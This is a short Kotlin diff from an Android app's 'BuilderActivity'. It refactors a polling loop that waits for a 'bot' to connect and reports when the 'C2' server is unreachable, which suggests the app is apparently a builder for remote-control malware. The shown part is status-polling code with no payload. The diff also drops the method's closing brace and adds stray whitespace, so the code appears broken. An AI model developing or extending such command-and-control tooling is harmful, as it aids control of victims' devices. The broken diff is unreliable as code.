@@ -589,7 +589,9 @@ class BuilderActivity : Activity() {
 
         btnSkip.setOnClickListener { stopPolling(); showBuilderScreen() }
 
-        pollRunnable = object : Runnable {
+      
+      
+            val poll = object : Runnable {
             override fun run() {
                 Thread {
                     try {
@@ -613,20 +615,22 @@ class BuilderActivity : Activity() {
                                 showBotConnected(botId, perms)
                             } else {
                                 tvState.text = "◦ waiting for bot to connect..."
-                                statusHandler.postDelayed(this@Runnable, 5_000)
+                                statusHandler.postDelayed(poll, 5_000)
                             }
                         }
                     } catch (_: Throwable) {
                         runOnUiThread {
                             tvState.text = "◦ C2 unreachable, retrying..."
-                            statusHandler.postDelayed(this@Runnable, 8_000)
+                            statusHandler.postDelayed(poll, 8_000)
                         }
                     }
                 }.start()
             }
         }
-        statusHandler.post(pollRunnable!!)
-    }
+        pollRunnable = poll
+        statusHandler.post(poll)  
+      
+      
 
     private fun stopPolling() {
         pollRunnable?.let { statusHandler.removeCallbacks(it) }
